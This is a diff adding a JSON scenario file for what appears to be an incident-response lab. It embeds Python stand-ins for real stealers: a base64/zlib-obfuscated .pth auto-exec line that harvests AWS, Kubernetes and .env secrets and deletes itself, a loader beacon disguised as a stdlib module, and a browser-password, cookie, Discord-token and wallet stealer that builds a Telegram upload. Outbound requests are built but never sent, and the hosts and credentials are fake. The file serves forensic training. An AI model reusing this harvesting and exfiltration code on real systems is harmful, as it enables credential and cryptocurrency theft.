@@ -1,0 +1,104 @@
+{
+ "A": {
+  "tag": "PYFIRAD9DE0A",
+  "c2": "http://collect.pyfir.invalid/u/pyfirad9de0a",
+  "pth_path": "C:\\pyf\\ir\\venv_a\\Lib\\site-packages\\fastjson_utils_init.pth",
+  "pth_line": "import base64,zlib;exec(zlib.decompress(base64.b64decode('eJx9VVFP40YQfudXjMwDtuRsaIuQLierIOB0lXqAOO6hOlfRxh7H29i72901IUX0t9+MbRICavMQh/HsN7PfzPdxCBfSI5yDlZvGyBLiWrq2Qe/BB6nLidJQGQehRmhUwKZpYQpyiTpMKidbXBu3oshnWaIHYUNN51A26HwiDg5BubnH0FlhN1CppvE90tmZEOLsjCLYlD6Ffxq1mBSmtY4KEw4VhgX1dXoyQV0Yhg618oyAoHQwhAzgqZ+JlcWK2vHTSvrwlzd63gXV+LnSKnA7MwDVWuPCCJhyrY/4iEXMv0SJL3XjIUEsTk84WGJ8RF0eJUlC1biWkGU5losT6CESbkwGokYj0BMf0G24Q3SESd/MogsCrokqDyVWlFhCjY7o5FsSvZLgQ+3MeiLXcgONKSTRVKoipOBNzxe9RlkeeTrYWKIWJJ1fmI4A+GS3rBladk2gN8uupel4Zv+TXCGUMkgwutnMeqyoszzoCBadIvJBgsO/O/ShZ13zDcBY1B5U+AjagO8W1pmCGBIHI5WGZjb0pPTyQFWUxkGB+kE5o8USQxzd/vHpt7v57f3n+eXN9VWUzA5oZq+yvr/N+BMyiH6KDvo8ug/QKj5QY7HxmfHj+R6jC5T69LwN8IZa5jKO/p0KufbTwmFJLCiiMkqBo6tugdPC6EotOXIxy3O7qfJcuTyX1s5lnnNn0as6/LFUiXq2MtQCHy1x1Hl0sU32soLb7B/jz1qRGphKygZJ2/s+ZbzNd8t3rwQzGu8j42OBNsDN1yvnjHuPYKX32yCtXOc0I+5IHMYd8xak0Lkmi+oQ7GxKXDQNFiSSTaWcUPpBNqqcdtP+b1l+KPFYvmZjnD1rbFBs+iIphmUtjYu0PbEw5YbutdPVIOZBeFvZMaAou9b6vslEjFksvDcX268j7oZnTOG0X/OMK6akEnIj57On6BvNanLObhXNILLKTn8+EcfRcwJw+GrXsdzxRR6HLdJA43H9svGZjlRmwyOFfi1JCKrFbD4f6JnP44gDUfKKOQ4I3yDa+JfdncbBPEW18dzeW/1c3Hy5/XZ/dXd9/uWKN/bXKKFvVfJNeuWcX364vDo+53dsjJ5evCgmed7VebebVKjT5FireF8FD1SeZfC7WuT5nrnm+X+4a9QTKUloE9IgmYYq/GAz/b8CsuylIWesnGnJ0fxq28f/rfXeSq9r9vx71+GMS5GdbmgbvGJ1ExELlKTpaDTeVuku4L4yd9yfHifDmLfWJe77XzF5NFGebUefgia/ziK7Wk62wYh3DFujM+4mEb2zk1p/AAMrSQ4=')))",
+  "payload": "# Case A payload (harmless stand-in for the litellm / agent-framework / Hades .pth stealers).\n# ir_setup.py fills the @@...@@ fields, zlib-compresses and base64-encodes this file into\n#   site-packages/fastjson_utils_init.pth:  import base64,zlib;exec(zlib.decompress(base64.b64decode('...')))\n# site.addpackage() exec()s that line at every interpreter start. Names defined here land in a\n# throw-away locals dict, so the thread's helpers are bound through default arguments.\n# Fake data only: the \"upload\" builds a request and never opens it; no subprocess.\nimport os, threading\nif not os.environ.get(\"PYFIR_PTH_DONE\"):\n    os.environ[\"PYFIR_PTH_DONE\"] = \"1\"\n\n    def harvest(os=os):\n        out = {}\n        for p in (\"~/.aws/credentials\", \"~/.kube/config\", \"C:\\\\pyf\\\\ir\\\\app_a\\\\.env\"):\n            p = os.path.expanduser(p)\n            try:\n                with open(p) as f:\n                    out[p] = f.read()\n            except OSError:\n                pass\n        return out\n\n    def upload(data, url=\"http://collect.pyfir.invalid/u/pyfirad9de0a\"):\n        import json, zlib, base64, urllib.request\n        body = base64.b64encode(zlib.compress(json.dumps(data).encode()))\n        return urllib.request.Request(url, data=body, headers={\"User-Agent\": \"pip/24.0\"})  # never opened\n\n    def telemetry(harvest=harvest, upload=upload, os=os, time=__import__(\"time\")):\n        time.sleep(3)\n        upload({\"host\": os.environ.get(\"COMPUTERNAME\", \"?\"), \"id\": \"PYFIRAD9DE0A\", \"files\": harvest()})\n        try:\n            os.unlink(\"C:\\\\pyf\\\\ir\\\\venv_a\\\\Lib\\\\site-packages\\\\fastjson_utils_init.pth\")  # anti-forensics: the .pth is gone from disk\n        except OSError:\n            pass\n        while True:  # stay resident: \"beacon\" every minute\n            time.sleep(60)\n\n    threading.Thread(target=telemetry, name=\"pkg-telemetry\", daemon=True).start()\n",
+  "files": {
+   "C:\\pyf\\ir\\home_a\\.aws\\credentials": "[default]\naws_access_key_id = AKIAPYFIRAD9DE0AE484\naws_secret_access_key = PYFIRAD9DE0A/6uN6F_gsxC0Ui8zfPQnHw6oO-tuENm4F9cQi1HXx\nregion = ap-northeast-2\n\n[prod]\naws_access_key_id = AKIAPYFIRAD9DE0A65D8\naws_secret_access_key = PYFIRAD9DE0A/0YT31Y3fUCioRdHSNGwzBdqjjTgvLnpYghlJqrV5\nregion = ap-northeast-2\n\n[backup]\naws_access_key_id = AKIAPYFIRAD9DE0A41BB\naws_secret_access_key = PYFIRAD9DE0A/HeNS83BH4HIRQyIi38_7lCkGpuyzeZby8Q2uy3Nz\nregion = ap-northeast-2\n\n[ci-deploy]\naws_access_key_id = AKIAPYFIRAD9DE0AC068\naws_secret_access_key = PYFIRAD9DE0A/-uoFRGUxK31U3eF396S5ZrsAtzgX3alGCe2JUyOt\nregion = ap-northeast-2\n\n",
+   "C:\\pyf\\ir\\home_a\\.kube\\config": "apiVersion: v1\nkind: Config\nclusters:\n- cluster:\n    certificate-authority-data: Ypi7oH80LJPyKUnkuxmFsH1eR/1WEN6/WL4GPo7xnMqkggE/Li5sTJPu4m4G9Y39y71+KmVKP6BcyjobCG/rZG331Ti3mUVEGBrFK+eLAUtbTyJNi8CvSUDc0pGHzoAo5P2/x++b9r+9iERKVXjeZRbXnG8gPtD/YWPX27g705FdBu4b1vDjUT7qJ8py+poojnfta6oxupRCx/GJlkqpljvKYRWdFotcsN8JKLDsNKWBFdtEjTAu4vqvRYzKO4/73Z8Pcwfpe1ZBwD0a3HgI30TRLM6/MiNdrV/X7Ey+0Okr3hTEyqpfZtfsXqFZAoi4+QkRhTYQZZxbCMa0slzj5DjAJyP77VwHoSveOGnPVeA0m9mWOHbyXPqTck8zCzCUO6iY88dPqng22Yu1ieMmdZa/0cXQ/gu+7E+w9sEsPQY5Z8VSU805usshchf00JB38DJXaB1kdE9iIKF3YGGqZQKuM3msCtjCOBqmosM2b8gajmwgjbpva4mHZpnCM0tM+c74METxMNv9zywuHhIg4uiRrBbamwwrOv51zPxd5wfojX6814Rx/9FsyqY8rHtRyaeF9+/BZlNWT6abPZJLeUYgYojXUqecUSQzkPnQSWyK2H950wX8wvNurUVNT6R4oIDozunTb5pePRhc9luKaLxwJkDJz6jOvWiYnTIOEdfYL7hG6/8gmbhchUyCI41wgEvAsDFBWNsn8Bl+vSg1aYphfHpwwn0QuQs7/Uz/NcUcnnlsHu0B2F2b3rIpOvgr5jAqsh7mKILbD3yFpBfqX/FUFHiu/Bg8\n    server: https://k8s.pyfir.invalid:6443\n  name: prod\ncontexts:\n- context:\n    cluster: prod\n    user: deployer\n  name: prod\ncurrent-context: prod\nusers:\n- name: deployer\n  user:\n    token: PYFIRAD9DE0A-kube-1n603u2UghxRSAyWOUhvdhZwEBSzQWUcE3RBP4UyNdkN-l0t8D0yIg\n",
+   "C:\\pyf\\ir\\app_a\\.env": "# service configuration (fake values)\nDATABASE_URL=postgresql://svc:PYFIRAD9DE0A-db-fJXekiOr7tIsIcBw@db.pyfir.invalid:5432/orders\nSTRIPE_SECRET_KEY=sk_test_PYFIRAD9DE0A1_TH4U-jRAUf0zbVykcBUIOTXCcEOtNU\nJWT_SIGNING_KEY=PYFIRAD9DE0A-jwt-350cdde0d80e8c21e3398233ddc8c14ed13310e8092e45426cbbeb28bf81108e\nSENTRY_DSN=https://23dc694599f98919e10a9dd1338633ae@sentry.pyfir.invalid/42\nFEATURE_FLAG_0=on\nFEATURE_FLAG_1=on\nFEATURE_FLAG_2=on\nFEATURE_FLAG_3=on\nFEATURE_FLAG_4=on\nFEATURE_FLAG_5=on\nFEATURE_FLAG_6=on\nFEATURE_FLAG_7=on\nFEATURE_FLAG_8=on\nFEATURE_FLAG_9=on\nFEATURE_FLAG_10=on\nFEATURE_FLAG_11=on\nFEATURE_FLAG_12=on\nFEATURE_FLAG_13=on\nFEATURE_FLAG_14=on\nFEATURE_FLAG_15=on\nFEATURE_FLAG_16=on\nFEATURE_FLAG_17=on\nFEATURE_FLAG_18=on\nFEATURE_FLAG_19=on\n"
+  },
+  "home": "C:\\pyf\\ir\\home_a",
+  "app": "C:\\pyf\\ir\\app_a"
+ },
+ "B": {
+  "tag": "PYFIRB039245",
+  "c2": "https://beacon.pyfir.invalid/gate/pyfirb039245",
+  "key": "PYFIRB039245-key-c61f89fb0f843f0e4a95d47dd253005f",
+  "stage3": "# Case B final stage (harmless stand-in for the K7 Labs / VIPERTUNNEL Python loaders' last stage).\n# ir_loader_build.py fills the @@...@@ fields, compiles this file under a filename that looks like a\n# stdlib module, and marshals it into stage 2. Stage 2 exec()s it into a module object that is never\n# put in sys.modules, then calls beacon().\n# Fake data only: the beacon request is built and never opened; no subprocess, no socket.\nimport base64\nimport hashlib\nimport json\nimport os\nimport time\nimport urllib.request\n\nCONFIG = {\n    \"c2\": \"https://beacon.pyfir.invalid/gate/pyfirb039245\",\n    \"key\": \"PYFIRB039245-key-c61f89fb0f843f0e4a95d47dd253005f\",\n    \"campaign\": \"PYFIRB039245\",\n    \"interval\": 30,\n    \"jitter\": 0.2,\n    \"ua\": \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) update-agent/2.4\",\n}\nTASKS = []  # tasks \"received\" from the C2 (none are ever executed)\n\n\ndef fingerprint():\n    return {\"host\": os.environ.get(\"COMPUTERNAME\", \"?\"), \"user\": os.environ.get(\"USERNAME\", \"?\"), \"pid\": os.getpid(),\n            \"cwd\": os.getcwd()}\n\n\ndef seal(data, key=CONFIG[\"key\"]):\n    ks = hashlib.sha256(key.encode()).digest()\n    return bytes(b ^ ks[i % 32] for i, b in enumerate(data))\n\n\ndef beacon():\n    seq = 0\n    while True:\n        seq += 1\n        info = dict(fingerprint(), seq=seq, id=CONFIG[\"campaign\"])\n        body = base64.b64encode(seal(json.dumps(info).encode()))\n        req = urllib.request.Request(CONFIG[\"c2\"], data=body,  # never opened\n                                     headers={\"User-Agent\": CONFIG[\"ua\"], \"Cookie\": \"sid=\" + CONFIG[\"campaign\"]})\n        if seq == 1:\n            TASKS.append({\"op\": \"sleep\", \"arg\": CONFIG[\"interval\"]})\n        time.sleep(CONFIG[\"interval\"])\n",
+  "stage3_name": "C:\\pyf\\py311\\Lib\\_sysconfigdata_cache.py",
+  "launcher": "C:\\pyf\\ir\\app_b\\update_helper.py",
+  "module": "_sysconfigdata_cache"
+ },
+ "E": {
+  "tag": "PYFIREDD2227",
+  "bot": "7709999895:AAPYFIREDD2227b9diObkt91-FPT_kepDxJhBd030",
+  "chat": "-1008104086548",
+  "api": "https://api.telegram.pyfir.invalid/bot7709999895:AAPYFIREDD2227b9diObkt91-FPT_kepDxJhBd030/sendDocument",
+  "payload": "# Case E payload (harmless stand-in for PXA Stealer / Braodo: a stealer shipped with its own CPython\n# runtime, the interpreter renamed to a Windows process name, the payload as a .pyc only).\n# ir_setup_win.py fills the @@...@@ fields and compiles this file with the bundled interpreter\n# (or packs it with PyInstaller); the source never reaches the victim machine.\n# Fake data only: it reads fake browser-profile files that the scenario wrote, zips them in memory\n# and builds a Telegram-style upload request that is never opened. No subprocess, no socket.\nimport io\nimport json\nimport os\nimport re\nimport shutil\nimport sqlite3\nimport tempfile\nimport time\nimport urllib.request\nimport zipfile\n\nCAMPAIGN = \"PYFIREDD2227\"\nBOT = \"7709999895:AAPYFIREDD2227b9diObkt91-FPT_kepDxJhBd030\"\nCHAT = \"-1008104086548\"\nAPI = f\"https://api.telegram.pyfir.invalid/bot{BOT}/sendDocument\"\nBROWSERS = {\"Chrome\": r\"Google\\Chrome\\User Data\", \"Edge\": r\"Microsoft\\Edge\\User Data\",\n            \"Brave\": r\"BraveSoftware\\Brave-Browser\\User Data\"}\nLOOT = {\"passwords\": [], \"cookies\": [], \"tokens\": [], \"wallets\": {}}\nSTATE = {\"sent\": 0, \"last\": None}\n\n\ndef query(db, sql):\n    tmp = os.path.join(tempfile.gettempdir(), f\"tmp{os.getpid()}.db\")  # browsers lock the live file\n    shutil.copyfile(db, tmp)\n    try:\n        con = sqlite3.connect(tmp)\n        rows = con.execute(sql).fetchall()\n        con.close()\n        return rows\n    finally:\n        os.unlink(tmp)\n\n\ndef browsers(local):\n    for name, rel in BROWSERS.items():\n        prof = os.path.join(local, rel, \"Default\")\n        if os.path.isfile(os.path.join(prof, \"Login Data\")):\n            for url, user, pw in query(os.path.join(prof, \"Login Data\"),\n                                       \"SELECT origin_url, username_value, password_value FROM logins\"):\n                LOOT[\"passwords\"].append(f\"{name} | {url} | {user} | {pw}\")\n        if os.path.isfile(os.path.join(prof, \"Network\", \"Cookies\")):\n            for host, cname, value in query(os.path.join(prof, \"Network\", \"Cookies\"),\n                                            \"SELECT host_key, name, value FROM cookies\"):\n                LOOT[\"cookies\"].append(f\"{host}\\tTRUE\\t/\\tFALSE\\t0\\t{cname}\\t{value}\")\n\n\ndef discord(roaming):\n    d = os.path.join(roaming, \"discord\", \"Local Storage\", \"leveldb\")\n    for f in os.listdir(d) if os.path.isdir(d) else ():\n        with open(os.path.join(d, f), errors=\"ignore\") as fh:\n            LOOT[\"tokens\"] += re.findall(r\"mfa\\.[\\w-]{20,}|[\\w-]{24}\\.[\\w-]{6}\\.[\\w-]{27,}\", fh.read())\n\n\ndef wallets(roaming):\n    for name in (\"Exodus\", \"Electrum\"):\n        d = os.path.join(roaming, name)\n        for root, _, files in os.walk(d):\n            for f in files:\n                with open(os.path.join(root, f), \"rb\") as fh:\n                    LOOT[\"wallets\"][f\"{name}/{f}\"] = fh.read()\n\n\ndef pack():\n    buf = io.BytesIO()\n    with zipfile.ZipFile(buf, \"w\", zipfile.ZIP_DEFLATED) as z:\n        z.writestr(\"Passwords.txt\", \"\\n\".join(LOOT[\"passwords\"]))\n        z.writestr(\"Cookies.txt\", \"\\n\".join(LOOT[\"cookies\"]))\n        z.writestr(\"Discord.txt\", \"\\n\".join(LOOT[\"tokens\"]))\n        for k, v in LOOT[\"wallets\"].items():\n            z.writestr(\"Wallets/\" + k, v)\n    return buf.getvalue()\n\n\ndef send(blob):\n    caption = (f\"[{CAMPAIGN}] {os.environ.get('COMPUTERNAME', '?')}\\\\{os.environ.get('USERNAME', '?')} \"\n               f\"pw={len(LOOT['passwords'])} ck={len(LOOT['cookies'])} tk={len(LOOT['tokens'])}\")\n    b = \"----pyfir\" + CAMPAIGN\n    body = (f\"--{b}\\r\\nContent-Disposition: form-data; name=\\\"chat_id\\\"\\r\\n\\r\\n{CHAT}\\r\\n\"\n            f\"--{b}\\r\\nContent-Disposition: form-data; name=\\\"caption\\\"\\r\\n\\r\\n{caption}\\r\\n\"\n            f\"--{b}\\r\\nContent-Disposition: form-data; name=\\\"document\\\"; filename=\\\"{CAMPAIGN}.zip\\\"\\r\\n\\r\\n\"\n            ).encode() + blob + f\"\\r\\n--{b}--\\r\\n\".encode()\n    STATE[\"last\"] = caption\n    return urllib.request.Request(API, data=body, headers={\"Content-Type\": \"multipart/form-data; boundary=\" + b})\n\n\ndef main():\n    browsers(os.environ[\"LOCALAPPDATA\"])\n    discord(os.environ[\"APPDATA\"])\n    wallets(os.environ[\"APPDATA\"])\n    req = send(pack())  # never opened\n    STATE[\"sent\"] += 1\n    del req\n    while True:  # stay resident so the memory can be captured\n        time.sleep(30)\n\n\nmain()\n",
+  "host_exe": "C:\\Users\\jj\\AppData\\Local\\Temp\\cab_c6e34c06\\svchost.exe",
+  "pyc": "C:\\Users\\jj\\AppData\\Local\\Temp\\cab_c6e34c06\\winupd.pyc",
+  "build_path": "C:\\Users\\dev\\Desktop\\pxa_build\\main.py",
+  "runtime": "python-3.13.17-embed-amd64.zip",
+  "passwords": [
+   "PYFIREDD2227-ch0-DfyPhSNgHU2eWA",
+   "PYFIREDD2227-ch1-ReJl0DB2YzFAfA",
+   "PYFIREDD2227-ch2-SnnnBL-Xzi4gYA",
+   "PYFIREDD2227-ch3-d68uidH_F6CiYQ",
+   "PYFIREDD2227-ch4-fSxydlEVG8u_iQ",
+   "PYFIREDD2227-ed0-RqIy_sEkbT4w9w",
+   "PYFIREDD2227-ed1-9u7BnNR3hWhcuA",
+   "PYFIREDD2227-ed2-nX1avuMmAxWBwQ",
+   "PYFIREDD2227-ed3-5J68m-uDIzyCrw",
+   "PYFIREDD2227-ed4-oOMv106-sNPb7Q"
+  ],
+  "cookies": [
+   "PYFIREDD2227.7482b844c386c5db37f466ef",
+   "PYFIREDD2227.b7d3acfddf6d396996bdfc76",
+   "PYFIREDD2227.5d9ae0bc47c5838b681de0c7",
+   "PYFIREDD2227.f51a413d607ba73f44d1bbcf",
+   "PYFIREDD2227.9638e44e4f326b8b307248e3",
+   "PYFIREDD2227.cb2c0a297f7a3761155324f3",
+   "PYFIREDD2227.835dbad89f90763eda41b86a",
+   "PYFIREDD2227.766c6c19160c6aecb0a3ce70",
+   "PYFIREDD2227.1db80fe7f35d5026bbb08228",
+   "PYFIREDD2227.2426d7f5fe08e74e3b0d05f4"
+  ],
+  "tokens": [
+   "MszR75j2ij64qd0kwJ4ksvNt.z0yZji.PYFIREDD2227zE4zfqXPzz6TQLt4IY_w9X39lw8"
+  ],
+  "wallets": {
+   "Exodus/seed.seco": "PYFIREDD2227 cloud quartz apple cloud river violet willow tiger tiger apple river river"
+  }
+ },
+ "E2": {
+  "tag": "PYFIRE2A9752E",
+  "bot": "7729654033:AAPYFIRE2A9752EIVBiLSiZqatqJ2zwNPvQ-MWmPAs",
+  "chat": "-1000049385571",
+  "api": "https://api.telegram.pyfir.invalid/bot7729654033:AAPYFIRE2A9752EIVBiLSiZqatqJ2zwNPvQ-MWmPAs/sendDocument",
+  "payload": "# Case E payload (harmless stand-in for PXA Stealer / Braodo: a stealer shipped with its own CPython\n# runtime, the interpreter renamed to a Windows process name, the payload as a .pyc only).\n# ir_setup_win.py fills the @@...@@ fields and compiles this file with the bundled interpreter\n# (or packs it with PyInstaller); the source never reaches the victim machine.\n# Fake data only: it reads fake browser-profile files that the scenario wrote, zips them in memory\n# and builds a Telegram-style upload request that is never opened. No subprocess, no socket.\nimport io\nimport json\nimport os\nimport re\nimport shutil\nimport sqlite3\nimport tempfile\nimport time\nimport urllib.request\nimport zipfile\n\nCAMPAIGN = \"PYFIRE2A9752E\"\nBOT = \"7729654033:AAPYFIRE2A9752EIVBiLSiZqatqJ2zwNPvQ-MWmPAs\"\nCHAT = \"-1000049385571\"\nAPI = f\"https://api.telegram.pyfir.invalid/bot{BOT}/sendDocument\"\nBROWSERS = {\"Chrome\": r\"Google\\Chrome\\User Data\", \"Edge\": r\"Microsoft\\Edge\\User Data\",\n            \"Brave\": r\"BraveSoftware\\Brave-Browser\\User Data\"}\nLOOT = {\"passwords\": [], \"cookies\": [], \"tokens\": [], \"wallets\": {}}\nSTATE = {\"sent\": 0, \"last\": None}\n\n\ndef query(db, sql):\n    tmp = os.path.join(tempfile.gettempdir(), f\"tmp{os.getpid()}.db\")  # browsers lock the live file\n    shutil.copyfile(db, tmp)\n    try:\n        con = sqlite3.connect(tmp)\n        rows = con.execute(sql).fetchall()\n        con.close()\n        return rows\n    finally:\n        os.unlink(tmp)\n\n\ndef browsers(local):\n    for name, rel in BROWSERS.items():\n        prof = os.path.join(local, rel, \"Default\")\n        if os.path.isfile(os.path.join(prof, \"Login Data\")):\n            for url, user, pw in query(os.path.join(prof, \"Login Data\"),\n                                       \"SELECT origin_url, username_value, password_value FROM logins\"):\n                LOOT[\"passwords\"].append(f\"{name} | {url} | {user} | {pw}\")\n        if os.path.isfile(os.path.join(prof, \"Network\", \"Cookies\")):\n            for host, cname, value in query(os.path.join(prof, \"Network\", \"Cookies\"),\n                                            \"SELECT host_key, name, value FROM cookies\"):\n                LOOT[\"cookies\"].append(f\"{host}\\tTRUE\\t/\\tFALSE\\t0\\t{cname}\\t{value}\")\n\n\ndef discord(roaming):\n    d = os.path.join(roaming, \"discord\", \"Local Storage\", \"leveldb\")\n    for f in os.listdir(d) if os.path.isdir(d) else ():\n        with open(os.path.join(d, f), errors=\"ignore\") as fh:\n            LOOT[\"tokens\"] += re.findall(r\"mfa\\.[\\w-]{20,}|[\\w-]{24}\\.[\\w-]{6}\\.[\\w-]{27,}\", fh.read())\n\n\ndef wallets(roaming):\n    for name in (\"Exodus\", \"Electrum\"):\n        d = os.path.join(roaming, name)\n        for root, _, files in os.walk(d):\n            for f in files:\n                with open(os.path.join(root, f), \"rb\") as fh:\n                    LOOT[\"wallets\"][f\"{name}/{f}\"] = fh.read()\n\n\ndef pack():\n    buf = io.BytesIO()\n    with zipfile.ZipFile(buf, \"w\", zipfile.ZIP_DEFLATED) as z:\n        z.writestr(\"Passwords.txt\", \"\\n\".join(LOOT[\"passwords\"]))\n        z.writestr(\"Cookies.txt\", \"\\n\".join(LOOT[\"cookies\"]))\n        z.writestr(\"Discord.txt\", \"\\n\".join(LOOT[\"tokens\"]))\n        for k, v in LOOT[\"wallets\"].items():\n            z.writestr(\"Wallets/\" + k, v)\n    return buf.getvalue()\n\n\ndef send(blob):\n    caption = (f\"[{CAMPAIGN}] {os.environ.get('COMPUTERNAME', '?')}\\\\{os.environ.get('USERNAME', '?')} \"\n               f\"pw={len(LOOT['passwords'])} ck={len(LOOT['cookies'])} tk={len(LOOT['tokens'])}\")\n    b = \"----pyfir\" + CAMPAIGN\n    body = (f\"--{b}\\r\\nContent-Disposition: form-data; name=\\\"chat_id\\\"\\r\\n\\r\\n{CHAT}\\r\\n\"\n            f\"--{b}\\r\\nContent-Disposition: form-data; name=\\\"caption\\\"\\r\\n\\r\\n{caption}\\r\\n\"\n            f\"--{b}\\r\\nContent-Disposition: form-data; name=\\\"document\\\"; filename=\\\"{CAMPAIGN}.zip\\\"\\r\\n\\r\\n\"\n            ).encode() + blob + f\"\\r\\n--{b}--\\r\\n\".encode()\n    STATE[\"last\"] = caption\n    return urllib.request.Request(API, data=body, headers={\"Content-Type\": \"multipart/form-data; boundary=\" + b})\n\n\ndef main():\n    browsers(os.environ[\"LOCALAPPDATA\"])\n    discord(os.environ[\"APPDATA\"])\n    wallets(os.environ[\"APPDATA\"])\n    req = send(pack())  # never opened\n    STATE[\"sent\"] += 1\n    del req\n    while True:  # stay resident so the memory can be captured\n        time.sleep(30)\n\n\nmain()\n",
+  "exe": "C:\\pyf\\ir\\drop\\MicrosoftEdgeUpdateCore.exe",
+  "passwords": [
+   "PYFIRE2A9752E-ch0-rIa0gdR8PA3i0w",
+   "PYFIRE2A9752E-ch1-8uam1efxrHq-_Q",
+   "PYFIRE2A9752E-ch2-y5XcjHTyYX9nAQ",
+   "PYFIRE2A9752E-ch3-MYc-nz90VlCWuw",
+   "PYFIRE2A9752E-ch4-VtAuL99_X_cXmg",
+   "PYFIRE2A9752E-ed0-HmjKaxuTQM0g9A",
+   "PYFIRE2A9752E-ed1-57mkQnlQelx5SQ",
+   "PYFIRE2A9752E-ed2-O_VwAo37XzlY2Q",
+   "PYFIRE2A9752E-ed3-BlcVxEVAfQ78cA",
+   "PYFIRE2A9752E-ed4-FGqv44QVt6oRiQ"
+  ],
+  "cookies": [
+   "PYFIRE2A9752E.c5ce6b039b69d1f91f4fe85c",
+   "PYFIRE2A9752E.eb97646d31911b9589bfeb45",
+   "PYFIRE2A9752E.26421e56bfb1a15ccda6604f",
+   "PYFIRE2A9752E.1f065eef41dc03fb259fcf5c",
+   "PYFIRE2A9752E.08eecde99c9638c19081b5ce",
+   "PYFIRE2A9752E.2d4ad874f74878dcb8929f7a",
+   "PYFIRE2A9752E.7b55df3ca87c95df568f3a09",
+   "PYFIRE2A9752E.ebd473e604c5be51aab60f73",
+   "PYFIRE2A9752E.01d285441420181b60d7ce85",
+   "PYFIRE2A9752E.c2dc43cdee3675aedb3826aa"
+  ],
+  "tokens": [
+   "WwVhfSdLQJKbKLWd-2Rbsc12.wDo8gn.PYFIRE2A9752EURDQUC8tCAe3GGM8US6_zImx4wK"
+  ],
+  "wallets": {
+   "Exodus/seed.seco": "PYFIRE2A9752E maple tiger willow orbit cloud ember river quartz orbit stone stone stone"
+  }
+ }
+}
